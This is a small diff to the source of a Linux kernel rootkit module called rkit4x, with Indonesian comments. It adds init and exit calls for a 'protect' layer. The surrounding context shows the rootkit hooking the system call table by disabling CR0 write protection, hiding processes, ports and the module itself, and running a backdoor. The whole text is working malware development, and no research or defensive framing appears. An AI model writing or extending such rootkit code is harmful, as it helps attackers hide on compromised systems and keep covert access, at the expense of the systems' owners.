@@ -140,6 +140,8 @@ static int __init rkit4x_init(void)
 	l4x_list_init(hide, hidepid, hideport);
 
 	ret = l4x_hooks_init();          /* sys_call_table + CR0.WP */
+	if (l4x_protect_init())
+		pr_warn("l4x: protect 4-lapis tidak aktif");
 	if (ret)
 		return ret;
 
@@ -158,6 +160,7 @@ static int __init rkit4x_init(void)
 static void __exit rkit4x_exit(void)
 {
 	l4x_modhide_exit();      /* otomatis tampilkan bila tersembunyi */
+	l4x_protect_exit();
 	l4x_backdoor_exit();
 	l4x_seq_exit();
 	l4x_hooks_exit();        /* kembalikan sys_call_table */
